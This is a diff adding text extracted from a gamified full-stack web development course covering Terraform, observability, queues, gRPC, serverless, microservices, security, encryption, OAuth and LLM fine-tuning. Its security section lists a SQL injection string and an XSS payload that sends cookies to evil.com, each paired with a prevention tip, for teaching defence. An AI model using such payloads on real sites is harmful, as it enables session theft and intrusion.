@@ -1,0 +1,1001 @@
+System
+1. The Binding Vow — Terraform Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Infrastructure as Code
+Reward: +250 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Infrastructure Automation
+Proceed? (Y/N)
+2. What is Infrastructure as Code?
+Aspect Manual IaC (Terraform)
+Setup Click through console Write code
+Reproducibility Manual documentation Run same code again
+Version Control None Git tracks changes
+Collaboration Screenshots & docs Code review
+Speed Hours/days Minutes
+3. Terraform Basics
+Terraform: Infrastructure as Code AI-Driven Full Stack Web Dev
+Page 3
+# main.tf
+terraform {
+required_providers {
+aws = {
+source = "hashicorp/aws"
+version = "~> 5.0"
+}
+}
+}
+provider "aws" {
+region = "us-east-1"
+}
+resource "aws_instance" "hunter_api" {
+ami = "ami-0c55b159cbfafe1f0"
+instance_type = "t3.micro"
+tags = {
+Name = "HunterAPI"
+}
+}
+resource "aws_db_instance" "hunter_db" {
+engine = "postgres"
+engine_version = "16"
+instance_class = "db.t3.micro"
+allocated_storage = 20
+db_name = "hunterdb"
+username = "admin"
+password = var.db_password
+}
+4. State Management
+# Initialize and plan
+terraform init
+terraform plan # preview changes
+terraform apply # apply changes
+terraform destroy # tear down
+# Store state remotely (recommended)
+terraform {
+backend "s3" {
+bucket = "my-terraform-state"
+key = "prod/terraform.tfstate"
+region = "us-east-1"
+}
+}
+5. Variables & Outputs
+Terraform: Infrastructure as Code AI-Driven Full Stack Web Dev
+Page 4
+# variables.tf
+variable "environment" {
+type = string
+default = "dev"
+description = "Deployment environment"
+}
+variable "db_password" {
+type = string
+sensitive = true
+}
+# outputs.tf
+output "api_public_ip" {
+value = aws_instance.hunter_api.public_ip
+}
+6. Your Quest: Provision Infrastructure
+ BOSS FIGHT
+BOSS FIGHT: Provision infrastructure with Terraform:
+1. EC2 instance for your application
+2. RDS PostgreSQL database
+3. S3 bucket for file storage
+4. Security groups and networking
+5. Store state in S3 backend
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Terraform Mastery
++250 Developer XP
+Skill Unlocked: Infrastructure Automation
+Rank: SSS+ → SSS+
+New Title: "Binding Vow Master"
+Your infrastructure is now code.
+The next Gate awaits: Monitoring.
+Terraform: Infrastructure as Code AI-Driven Full Stack Web Dev
+Page 5
+References & Official Sources
+1. Terraform Documentation
+https://developer.hashicorp.com/terraform/docs
+2. Terraform Registry
+https://registry.terraform.io/
+3. AWS Provider Docs
+https://registry.terraform.io/providers/hashicorp/aws/latest/docs
+Monitoring & Observability:
+The Six Eyes
+Arc 5: Jujutsu Corps — Gate 29 of 46
+Rank: SSS+ → SSS+ · +200 XP · Skill: System Visibi
+lity
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+Monitoring & Observability: The Six Eyes AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Six Eyes — Observability Unveiled
+2. What is Observability?
+3. The Three Pillars — Logs, Metrics, Traces
+4. Prometheus & Grafana
+5. Log Management with Loki/ELK
+6. Error Tracking with Sentry
+7. Uptime Monitoring
+8. Your Quest: Set Up Monitoring
+ THE SYSTEM SAYS
+"The Six Eyes see everything. Monitoring and observability give you the same power — you see
+every error, every slowdown, every anomaly before it becomes a catastrophe." — The Developer
+System
+1. The Six Eyes — Observability Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Monitoring & Observability
+Reward: +200 Developer XP
+Rank Required: SSS+
+Skill to Unlock: System Visibility
+Proceed? (Y/N)
+2. The Three Pillars
+Pillar What It Captures Tools
+Logs Discrete events and errors Winston, Pino, ELK, Loki
+Metrics Numeric measurements over time Prometheus, Datadog, New Relic
+Traces Request flow through services Jaeger, Zipkin, OpenTelemetry
+3. Structured Logging
+Monitoring & Observability: The Six Eyes AI-Driven Full Stack Web Dev
+Page 3
+// Winston structured logging
+import winston from "winston";
+const logger = winston.createLogger({
+format: winston.format.combine(
+winston.format.timestamp(),
+winston.format.json()
+),
+transports: [
+new winston.transports.File({ filename: "error.log", level: "error" }),
+new winston.transports.File({ filename: "combined.log" })
+]
+});
+logger.error("Failed to fetch hunter", {
+hunterId: 1,
+error: error.message,
+stack: error.stack
+});
+4. Prometheus & Grafana
+// Express middleware for Prometheus metrics
+import { collectDefaultMetrics, Counter, Histogram } from "prom-client";
+collectDefaultMetrics();
+const httpRequests = new Counter({
+name: "http_requests_total",
+help: "Total HTTP requests",
+labelNames: ["method", "route", "status"]
+});
+const httpDuration = new Histogram({
+name: "http_request_duration_seconds",
+help: "Request duration",
+labelNames: ["method", "route"]
+});
+app.use((req, res, next) => {
+const end = httpDuration.startTimer();
+res.on("finish", () => {
+httpRequests.inc({ method: req.method, route: req.path, status: res.statusCode });
+end({ method: req.method, route: req.path });
+});
+next();
+});
+5. Error Tracking with Sentry
+Monitoring & Observability: The Six Eyes AI-Driven Full Stack Web Dev
+Page 4
+import * as Sentry from "@sentry/node";
+Sentry.init({
+dsn: process.env.SENTRY_DSN,
+environment: process.env.NODE_ENV,
+tracesSampleRate: 1.0,
+});
+// Capture errors
+try {
+await riskyOperation();
+} catch (error) {
+Sentry.captureException(error);
+}
+// Capture messages
+Sentry.captureMessage("Deployment completed", "info");
+6. Your Quest: Set Up Monitoring
+ BOSS FIGHT
+BOSS FIGHT: Set up observability:
+1. Structured logging with Winston
+2. Prometheus metrics for HTTP requests
+3. Grafana dashboards for visualization
+4. Sentry for error tracking
+5. Uptime monitoring with BetterStack
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Monitoring Mastery
++200 Developer XP
+Skill Unlocked: System Visibility
+Rank: SSS+ → SSS+
+New Title: "Six Eyes"
+Nothing escapes your sight.
+The next Arc awaits: Kaiju Defense Force.
+Monitoring & Observability: The Six Eyes AI-Driven Full Stack Web Dev
+Page 5
+References & Official Sources
+1. Prometheus Documentation
+https://prometheus.io/docs/
+2. Grafana Documentation
+https://grafana.com/docs/
+3. Sentry JavaScript SDK
+https://docs.sentry.io/platforms/javascript/
+4. OpenTelemetry Docs
+https://opentelemetry.io/docs/
+5. Winston Logger
+https://github.com/winstonjs/winston
+Message Queues:
+Async Communication
+Arc 6: Kaiju Defense — Gate 30 of 46
+Rank: SSS+ → SSS+ · +250 XP · Skill: Event-Driven
+Architecture
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+Message Queues: Async Communication AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Signal — Message Queues Unveiled
+2. Why Message Queues?
+3. Kafka — Event Streaming
+4. RabbitMQ — Traditional Queue
+5. Redis Pub/Sub
+6. Use Cases & Patterns
+7. Your Quest: Implement a Queue
+ THE SYSTEM SAYS
+"When the kaiju attacks, you cannot wait for a response. Message queues let services communicate
+asynchronously — send a message and continue fighting. No blocking, no waiting." — The System
+1. The Signal — Message Queues Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Async Communication
+Reward: +250 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Event-Driven Architecture
+Proceed? (Y/N)
+2. Why Message Queues?
+Benefit Description
+Decoupling Services don't need to know about each other
+Scalability Process messages at your own pace
+Reliability Messages persist until processed
+Buffering Absorb traffic spikes
+Async Processing Non-blocking operations
+Producer■Service Message■Queue Consumer■1 Consumer■2 Consumer■3
+3. Kafka — Event Streaming
+Message Queues: Async Communication AI-Driven Full Stack Web Dev
+Page 3
+// Kafka producer
+import { Kafka } from "kafkajs";
+const kafka = new Kafka({ clientId: "hunter-api", brokers: ["localhost:9092"] });
+const producer = kafka.producer();
+await producer.connect();
+await producer.send({
+topic: "hunter-events",
+messages: [
+{ key: "level-up", value: JSON.stringify({ hunterId: 1, newLevel: 100 }) }
+]
+});
+// Kafka consumer
+const consumer = kafka.consumer({ groupId: "notification-service" });
+await consumer.connect();
+await consumer.subscribe({ topic: "hunter-events" });
+await consumer.run({
+eachMessage: async ({ message }) => {
+const event = JSON.parse(message.value.toString());
+console.log("Received:", event);
+}
+});
+4. RabbitMQ — Traditional Queue
+import amqplib from "amqplib";
+const conn = await amqplib.connect("amqp://localhost");
+const channel = await conn.createChannel();
+// Send
+await channel.assertQueue("hunters", { durable: true });
+channel.sendToQueue("hunters", Buffer.from("New hunter registered"), {
+persistent: true
+});
+// Receive
+channel.consume("hunters", (msg) => {
+console.log("Received:", msg.content.toString());
+channel.ack(msg);
+});
+5. Use Cases & Patterns
+Pattern Description Example
+Event Sourcing Store events, not state Audit trail, undo
+CQRS Separate read/write models Scalable reads
+Saga Distributed transactions Order processing
+Fan-Out One message, many consumers Notifications
+6. Your Quest: Implement a Queue
+Message Queues: Async Communication AI-Driven Full Stack Web Dev
+Page 4
+ BOSS FIGHT
+BOSS FIGHT: Implement message queue:
+1. Set up Redis Bull queue for job processing
+2. Create email notification worker
+3. Add retry logic for failed jobs
+4. Monitor queue metrics
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Message Queue Mastery
++250 Developer XP
+Skill Unlocked: Event-Driven Architecture
+Rank: SSS+ → SSS+
+New Title: "Signal Master"
+Your services now communicate async.
+The next Gate awaits: gRPC.
+Message Queues: Async Communication AI-Driven Full Stack Web Dev
+Page 5
+References & Official Sources
+1. Apache Kafka Documentation
+https://kafka.apache.org/documentation/
+2. RabbitMQ Documentation
+https://www.rabbitmq.com/docs
+3. BullMQ Documentation
+https://docs.bullmq.io/
+4. Redis Pub/Sub
+https://redis.io/docs/interact/pubsub/
+gRPC:
+High-Performance Communication
+Arc 6: Kaiju Defense — Gate 31 of 46
+Rank: SSS+ → SSS+ · +200 XP · Skill: High-Performa
+nce APIs
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+gRPC: High-Performance Communication AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Speed Force — gRPC Unveiled
+2. What is gRPC?
+3. Protocol Buffers
+4. gRPC Service Definition
+5. Streaming RPC
+6. gRPC vs REST
+7. Your Quest: Build a gRPC Service
+ THE SYSTEM SAYS
+"When milliseconds matter, gRPC is your weapon. Binary protocols, HTTP/2, streaming — it is the
+fastest way for services to communicate." — The Developer System
+1. The Speed Force — gRPC Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master gRPC Communication
+Reward: +200 Developer XP
+Rank Required: SSS+
+Skill to Unlock: High-Performance APIs
+Proceed? (Y/N)
+2. What is gRPC?
+gRPC is a high-performance RPC framework created by Google. It uses Protocol Buffers for serialization
+and HTTP/2 for transport.
+Aspect REST gRPC
+Protocol HTTP/1.1 HTTP/2
+Format JSON (text) Protobuf (binary)
+Speed Slower Up to 10x faster
+Streaming Not native Bidirectional streaming
+Code Gen Manual (OpenAPI) Automatic from .proto
+Browser Native Needs gRPC-Web proxy
+3. Protocol Buffers
+gRPC: High-Performance Communication AI-Driven Full Stack Web Dev
+Page 3
+// hunter.proto
+syntax = "proto3";
+package hunter;
+service HunterService {
+rpc GetHunter (GetHunterRequest) returns (Hunter);
+rpc ListHunters (ListHuntersRequest) returns (stream Hunter);
+}
+message Hunter {
+int32 id = 1;
+string name = 2;
+int32 level = 3;
+string rank = 4;
+}
+message GetHunterRequest {
+int32 id = 1;
+}
+message ListHuntersRequest {
+int32 page_size = 1;
+string page_token = 2;
+}
+4. Streaming RPC
+// Server streaming
+rpc StreamLevels (StreamLevelsRequest) returns (stream LevelEvent);
+// Client streaming
+rpc UploadHunters (stream Hunter) returns (UploadResponse);
+// Bidirectional streaming
+rpc Chat (stream ChatMessage) returns (stream ChatMessage);
+5. Your Quest: Build a gRPC Service
+ BOSS FIGHT
+BOSS FIGHT: Build a gRPC service:
+1. Define .proto file with service and messages
+2. Generate server and client code
+3. Implement server with streaming
+4. Create Node.js client
+5. Compare performance with REST
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: gRPC Mastery
++200 Developer XP
+Skill Unlocked: High-Performance APIs
+Rank: SSS+ → SSS+
+New Title: "Speed Force"
+Your APIs are now lightning fast.
+The next Gate awaits: Serverless.
+gRPC: High-Performance Communication AI-Driven Full Stack Web Dev
+Page 4
+References & Official Sources
+1. gRPC Official Documentation
+https://grpc.io/docs/
+2. Protocol Buffers Guide
+https://protobuf.dev/programming-guides/proto3/
+3. gRPC Node.js
+https://grpc.io/docs/languages/node/
+Serverless: No
+Infrastructure, Just Code
+Arc 6: Kaiju Defense — Gate 32 of 46
+Rank: SSS+ → SSS+ · +200 XP · Skill: Zero-Infrastr
+ucture
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+Serverless: No Infrastructure, Just Code AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Ethereal — Serverless Unveiled
+2. What is Serverless?
+3. AWS Lambda & Vercel Functions
+4. Cold Starts & Performance
+5. Serverless Databases
+6. Serverless Architecture Patterns
+7. Your Quest: Build Serverless
+ THE SYSTEM SAYS
+"Serverless doesn't mean no servers. It means someone else manages them. You write functions,
+deploy them, and they scale infinitely. Like magic — but real." — The Developer System
+1. The Ethereal — Serverless Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Serverless Architecture
+Reward: +200 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Zero-Infrastructure
+Proceed? (Y/N)
+2. What is Serverless?
+Feature Description
+No Server Management Provider manages infrastructure
+Pay Per Use Only pay for execution time
+Auto-Scaling Handles 0 to millions of requests
+Event-Driven Triggered by HTTP, queues, schedules
+Stateless Each invocation is independent
+3. Vercel Functions
+Serverless: No Infrastructure, Just Code AI-Driven Full Stack Web Dev
+Page 3
+// app/api/hunters/route.ts (Next.js on Vercel)
+import { NextResponse } from "next/server";
+export async function GET() {
+const hunters = await db.query("SELECT * FROM hunters");
+return NextResponse.json(hunters);
+}
+// app/api/cron/cleanup/route.ts
+export async function GET(request) {
+const authHeader = request.headers.get("authorization");
+if (authHeader !== `Bearer ${process.env.CRON_SECRET}`) {
+return new Response("Unauthorized", { status: 401 });
+}
+// Run cleanup task
+await cleanupOldData();
+return NextResponse.json({ success: true });
+}
+4. Cold Starts & Performance
+Factor Impact Mitigation
+Runtime Node.js faster than Python Use lightweight runtimes
+Package Size Larger = slower start Tree-shake, minimize deps
+Memory More memory = more CPU Right-size function memory
+Region Farther = higher latency Deploy to multiple regions
+5. Serverless Architecture Patterns
+Pattern Use Case
+API Gateway + Functions REST/GraphQL APIs
+Queue + Worker Functions Background job processing
+Scheduled Functions Cron jobs, cleanup tasks
+Event-Driven React to database/storage events
+6. Your Quest: Build Serverless
+ BOSS FIGHT
+BOSS FIGHT: Build serverless applications:
+1. Vercel API route for data processing
+2. Scheduled function for daily cleanup
+3. Image processing with Cloudinary functions
+4. Webhook handler for payment processing
+Serverless: No Infrastructure, Just Code AI-Driven Full Stack Web Dev
+Page 4
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Serverless Mastery
++200 Developer XP
+Skill Unlocked: Zero-Infrastructure
+Rank: SSS+ → SSS+
+New Title: "Ethereal Coder"
+Servers have vanished from your concerns.
+The next Gate awaits: Microservices.
+Serverless: No Infrastructure, Just Code AI-Driven Full Stack Web Dev
+Page 5
+References & Official Sources
+1. Vercel Serverless Functions
+https://vercel.com/docs/functions
+2. AWS Lambda Documentation
+https://docs.aws.amazon.com/lambda/
+3. Serverless Framework
+https://www.serverless.com/framework/docs
+Microservices: The
+Kaiju Defense
+Arc 6: Kaiju Defense — Gate 33 of 46
+Rank: SSS+ → SSS+ · +250 XP · Skill: Distributed S
+ystems
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+Microservices: The Kaiju Defense AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Kaiju Defense — Microservices Unveiled
+2. What are Microservices?
+3. Monolith vs Microservices
+4. Service Communication
+5. Data Management
+6. Deployment & Orchestration
+7. Your Quest: Decompose a Monolith
+ THE SYSTEM SAYS
+"A kaiju is too big for one fighter. Microservices break your monolith into smaller, independent
+services. Each one fights its own battle. Together, they defeat the kaiju." — The System
+1. The Kaiju Defense — Microservices Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Microservices Architecture
+Reward: +250 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Distributed Systems
+Proceed? (Y/N)
+2. What are Microservices?
+Microservices architecture structures an application as a collection of loosely coupled, independently
+deployable services.
+Aspect Description
+Single Responsibility Each service does one thing well
+Independent Deployment Deploy without touching other services
+Polyglot Different services, different technologies
+Decentralized Data Each service owns its data
+Fault Isolation One service fails, others continue
+3. Monolith vs Microservices
+Aspect Monolith Microservices
+Development Simple initially Complex from start
+Deployment Deploy whole app Deploy individual services
+Scaling Scale entire app Scale per service
+Technology One stack Polyglot
+Microservices: The Kaiju Defense AI-Driven Full Stack Web Dev
+Page 3
+Aspect Monolith Microservices
+Team Structure Small teams Cross-functional teams
+Debugging Simple stack traces Distributed tracing needed
+4. Service Communication
+API■Gateway Auth■Service Hunter■Service Notification■Service Database■Per Service
+5. Data Management
+# Database per service pattern
+# Service A: PostgreSQL (hunters table)
+# Service B: MongoDB (notifications collection)
+# Service C: Redis (session cache)
+# Saga pattern for distributed transactions
+1. Order Service: Create order
+2. Payment Service: Process payment
+3. Inventory Service: Reserve items
+4. Shipping Service: Schedule delivery
+# If any step fails, previous steps are compensated
+6. Your Quest: Decompose a Monolith
+ BOSS FIGHT
+BOSS FIGHT: Decompose a monolith:
+1. Identify bounded contexts
+2. Extract user/auth service
+3. Extract hunter service
+4. Add API gateway
+5. Implement distributed tracing
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Microservices Mastery
++250 Developer XP
+Skill Unlocked: Distributed Systems
+Rank: SSS+ → SSS+
+New Title: "Kaiju Slayer"
+Your monolith is now defeated.
+The next Gate awaits: Penetration Testing.
+Microservices: The Kaiju Defense AI-Driven Full Stack Web Dev
+Page 4
+References & Official Sources
+1. Microservices.io Patterns
+https://microservices.io/patterns/
+2. NGINX Microservices Guide
+https://www.nginx.com/blog/introduction-to-modern-load-balancing-and-microservices/
+3. Sam Newman — Building Microservices
+https://samnewman.io/books/building_microservices_2nd_edition/
+Penetration Testing
+& Security
+Arc 6: Kaiju Defense — Gate 34 of 46
+Rank: SSS+ → SSS+ · +250 XP · Skill: Security Audi
+ting
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+Penetration Testing & Security AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Defense Force — Security Unveiled
+2. What is Penetration Testing?
+3. OWASP Top 10
+4. Common Attack Vectors
+5. Security Testing Tools
+6. Secure Coding Practices
+7. Your Quest: Security Audit
+ THE SYSTEM SAYS
+"A kaiju that knows your weaknesses will exploit them. Penetration testing finds those weaknesses
+before the enemy does. Security is not optional — it is survival." — The Developer System
+1. The Defense Force — Security Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Web Security
+Reward: +250 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Security Auditing
+Proceed? (Y/N)
+2. OWASP Top 10
+Rank Vulnerability Description
+A01 Broken Access Control Users acting beyond their permissions
+A02 Cryptographic Failures Sensitive data exposure
+A03 Injection SQL, NoSQL, OS command injection
+A04 Insecure Design Missing security architecture
+A05 Security Misconfiguration Default configs, unnecessary features
+A06 Vulnerable Components Outdated libraries with known CVEs
+A07 Auth Failures Weak passwords, session issues
+A08 Data Integrity Failures Insecure deserialization
+A09 Logging Failures Insufficient monitoring
+A10 SSRF Server-side request forgery
+3. Common Attack Vectors
+Penetration Testing & Security AI-Driven Full Stack Web Dev
+Page 3
+# SQL Injection
+" OR 1=1 --
+# Prevention: Use parameterized queries
+# XSS (Cross-Site Scripting)
+<script>document.location="https://evil.com/?c="+document.cookie</script>
+# Prevention: Sanitize input, use CSP headers
+# CSRF (Cross-Site Request Forgery)
+# Prevention: Use CSRF tokens
+# CSRF tokens
+app.use(csurf({ cookie: true }));
+app.use((req, res, next) => {
+res.locals.csrfToken = req.csrfToken();
+next();
+});
+4. Security Testing Tools
+Tool Purpose Type
+OWASP ZAP Web app vulnerability scanner Automated
+Burp Suite Web security testing platform Manual + Auto
+npm audit Check dependencies for CVEs CLI
+Snyk Vulnerability scanning in CI/CD Platform
+Helmet.js Security headers for Express Library
+5. Secure Coding Practices
+ BOSS FIGHT
+BOSS FIGHT: Security Checklist:
+1. Sanitize all user inputs
+2. Use parameterized queries (never string concatenation)
+3. Set security headers with Helmet
+4. Implement rate limiting
+5. Use HTTPS everywhere
+6. Keep dependencies updated
+7. Never store secrets in code
+8. Use CSP (Content Security Policy) headers
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Security Mastery
++250 Developer XP
+Skill Unlocked: Security Auditing
+Rank: SSS+ → SSS+
+New Title: "Defense Force"
+Your systems are now hardened.
+The next Gate awaits: Encryption.
+Penetration Testing & Security AI-Driven Full Stack Web Dev
+Page 4
+References & Official Sources
+1. OWASP Top 10
+https://owasp.org/www-project-top-ten/
+2. OWASP Cheat Sheet Series
+https://cheatsheetseries.owasp.org/
+3. Helmet.js Documentation
+https://helmetjs.github.io/
+4. Snyk Documentation
+https://docs.snyk.io/
+Encryption &
+Cryptography: The Cipher
+Arc 6: Kaiju Defense — Gate 35 of 46
+Rank: SSS+ → SSS+ · +200 XP · Skill: Data Protecti
+on
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+Encryption & Cryptography: The Cipher AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Cipher — Encryption Unveiled
+2. Symmetric vs Asymmetric Encryption
+3. Hashing Algorithms
+4. TLS/SSL
+5. Data Encryption at Rest
+6. Key Management
+7. Your Quest: Encrypt Everything
+ THE SYSTEM SAYS
+"Encryption is the invisible shield. It protects your data even when the enemy captures it. Without
+encryption, every communication is a battle cry the enemy can hear." — The Developer System
+1. The Cipher — Encryption Unveiled
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master Encryption
+Reward: +200 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Data Protection
+Proceed? (Y/N)
+2. Symmetric vs Asymmetric
+Type Key Speed Use Case
+Symmetric Same key for encrypt/decrypt Fast Data at rest, bulk encryption
+Asymmetric Public + private key pair Slow Key exchange, digital
+signatures
+// Symmetric encryption (AES)
+import crypto from "crypto";
+function encrypt(text, secret) {
+const iv = crypto.randomBytes(16);
+const cipher = crypto.createCipheriv("aes-256-cbc", secret, iv);
+let encrypted = cipher.update(text, "utf8", "hex");
+encrypted += cipher.final("hex");
+return iv.toString("hex") + ":" + encrypted;
+}
+// Password hashing (bcrypt)
+import bcrypt from "bcrypt";
+const hash = await bcrypt.hash(password, 12);
+const match = await bcrypt.compare(password, hash);
+3. Hashing Algorithms
+Encryption & Cryptography: The Cipher AI-Driven Full Stack Web Dev
+Page 3
+Algorithm Output Speed Use Case
+MD5 128-bit Fast Checksums (not security)
+SHA-256 256-bit Medium Data integrity
+bcrypt Variable Slow Password hashing
+Argon2 Variable Slow Password hashing
+(recommended)
+4. Key Management
+ SYSTEM NOTIFICATION
+KEY MANAGEMENT RULES
+1. Never hardcode keys in source code
+2. Use environment variables for keys
+3. Rotate keys regularly
+4. Use key management services (AWS KMS, Vault)
+5. Never commit keys to Git
+5. Your Quest: Encrypt Everything
+ BOSS FIGHT
+BOSS FIGHT: Implement encryption:
+1. Hash passwords with bcrypt
+2. Encrypt sensitive data at rest
+3. Use HTTPS everywhere
+4. Implement JWT with secure algorithms
+5. Set up proper key rotation
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: Encryption Mastery
++200 Developer XP
+Skill Unlocked: Data Protection
+Rank: SSS+ → SSS+
+New Title: "Cipher Master"
+Your data is now encrypted.
+The next Gate awaits: OAuth 2.0 Deep Dive.
+Encryption & Cryptography: The Cipher AI-Driven Full Stack Web Dev
+Page 4
+References & Official Sources
+1. Node.js Crypto Documentation
+https://nodejs.org/api/crypto.html
+2. OWASP Cryptographic Failures
+https://owasp.org/Top10/A02_2021-Cryptographic_Failures/
+3. Auth0 JWT Best Practices
+https://auth0.com/docs/secure/tokens/json-web-tokens
+OAuth 2.0
+Deep Dive
+Arc 6: Kaiju Defense — Gate 36 of 46
+Rank: SSS+ → SSS+ · +200 XP · Skill: Authorization
+ Flows
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+OAuth 2.0 Deep Dive AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Authorization Code — OAuth Deep Dive
+2. OAuth 2.0 Concepts
+3. Grant Types
+4. Authorization Code Flow with PKCE
+5. Token Management
+6. Scopes & Permissions
+7. Your Quest: Implement OAuth
+ THE SYSTEM SAYS
+"OAuth 2.0 is the gatekeeper of the modern web. It lets users grant limited access without sharing
+credentials. Master it, and you control who enters your kingdom." — The Developer System
+1. The Authorization Code — OAuth Deep Dive
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master OAuth 2.0
+Reward: +200 Developer XP
+Rank Required: SSS+
+Skill to Unlock: Authorization Flows
+Proceed? (Y/N)
+2. OAuth 2.0 Concepts
+Role Description Example
+Resource Owner The user who owns the data You (the hunter)
+Client The application requesting access Your web app
+Authorization Server Issues tokens after auth Google, GitHub
+Resource Server Hosts the protected data Google API, GitHub API
+3. Grant Types
+Grant Type Use Case Security
+Authorization Code Server-side web apps High
+Authorization Code + PKCE SPAs, mobile apps Very High
+Client Credentials Machine-to-machine High
+Device Code Smart TVs, CLI tools Medium
+4. Authorization Code Flow with PKCE
+OAuth 2.0 Deep Dive AI-Driven Full Stack Web Dev
+Page 3
+Generate■Code Verifier Redirect
+to■Auth Server
+User■Consents Receive■Auth Code Exchange for■Tokens
+// 1. Generate PKCE challenge
+import crypto from "crypto";
+const codeVerifier = crypto.randomBytes(32).toString("base64url");
+const codeChallenge = crypto.createHash("sha256")
+.update(codeVerifier)
+.digest("base64url");
+// 2. Redirect to authorization URL
+const authUrl = new URL("https://accounts.google.com/o/oauth2/v2/auth");
+authUrl.searchParams.set("client_id", CLIENT_ID);
+authUrl.searchParams.set("redirect_uri", REDIRECT_URI);
+authUrl.searchParams.set("code_challenge", codeChallenge);
+authUrl.searchParams.set("code_challenge_method", "S256");
+// 3. Exchange code for tokens
+const tokenResponse = await fetch("https://oauth2.googleapis.com/token", {
+method: "POST",
+body: JSON.stringify({
+code: authCode,
+code_verifier: codeVerifier,
+client_id: CLIENT_ID
+})
+});
+5. Scopes & Permissions
+# Request specific scopes
+openid profile email
+https://www.googleapis.com/auth/drive.readonly
+https://api.github.com/user repo
+# Always request minimum required scopes
+# Never request more than you need
+6. Your Quest: Implement OAuth
+ BOSS FIGHT
+BOSS FIGHT: Implement OAuth 2.0:
+1. Google OAuth login with PKCE
+2. GitHub OAuth login
+3. Store tokens securely (httpOnly cookies)
+4. Implement token refresh
+5. Handle scope permissions
+OAuth 2.0 Deep Dive AI-Driven Full Stack Web Dev
+Page 4
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: OAuth 2.0 Mastery
++200 Developer XP
+Skill Unlocked: Authorization Flows
+Rank: SSS+ → SSS+
+New Title: "Auth Master"
+Your authorization is now bulletproof.
+The next Arc awaits: Shadow Throne.
+OAuth 2.0 Deep Dive AI-Driven Full Stack Web Dev
+Page 5
+References & Official Sources
+1. OAuth 2.0 Specification (RFC 6749)
+https://datatracker.ietf.org/doc/html/rfc6749
+2. OAuth.net
+https://oauth.net/
+3. Auth0 OAuth Guide
+https://auth0.com/docs/authenticate/protocols/oauth
+4. Google OAuth 2.0 Docs
+https://developers.google.com/identity/protocols/oauth2
+LLM Fine-tuning:
+Training Your AI
+Arc 7: Shadow Throne — Gate 37 of 46
+Rank: SSS+ → SSS+ · +300 XP · Skill: AI Customizat
+ion
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+LLM Fine-tuning: Training Your AI AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The Shadow Throne — LLM Fine-tuning
+2. What is Fine-tuning?
+3. Data Preparation
+4. Training Methods
+5. Evaluation & Testing
+6. Deployment
+7. Your Quest: Fine-tune a Model
+ THE SYSTEM SAYS
+"A base LLM is a wild shadow — powerful but unrefined. Fine-tuning is the process of taming it,
+teaching it your domain, your language, your rules. This is the Shadow Throne." — The Developer
+System
+1. The Shadow Throne — LLM Fine-tuning
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master LLM Fine-tuning
+Reward: +300 Developer XP
+Rank Required: SSS+
+Skill to Unlock: AI Customization
+Proceed? (Y/N)
+2. What is Fine-tuning?
+Approach Description Cost
+Prompt Engineering Guide with prompts Low
+RAG Retrieve + generate Medium
+Fine-tuning Train on custom data High
+Training from Scratch Full training Very High
+3. Data Preparation
+LLM Fine-tuning: Training Your AI AI-Driven Full Stack Web Dev
+Page 3
+# Fine-tuning data format (JSONL)
+{"messages": [{"role": "system", "content": "You are a hunter expert."},
+{"role": "user", "content": "What rank is Jin-Woo?"},
+{"role": "assistant", "content": "S-Rank, the Shadow Monarch."}]}
+{"messages": [{"role": "user", "content": "Explain shadow extraction."},
+{"role": "assistant", "content": "Defeating a monster and turning it into a shadow soldier."}]}
+# Quality guidelines
+# 1. Minimum 10-100 examples (more is better)
+# 2. Consistent format and style
+# 3. Diverse, representative examples
+# 4. Accurate, verified content
+4. Training Methods
+Method Description When to Use
+Full Fine-tuning Update all parameters Large datasets, custom domain
+LoRA Low-rank adaptation Limited compute, good results
+QLoRA Quantized LoRA Even less compute needed
+RLHF Reinforcement learning from human
+feedback
+Alignment, safety
+5. Evaluation & Testing
+# Evaluation metrics
+1. Perplexity — how surprised the model is
+2. BLEU/ROUGE — text similarity scores
+3. Human evaluation — expert review
+4. Domain-specific benchmarks
+# Test set should be separate from training data
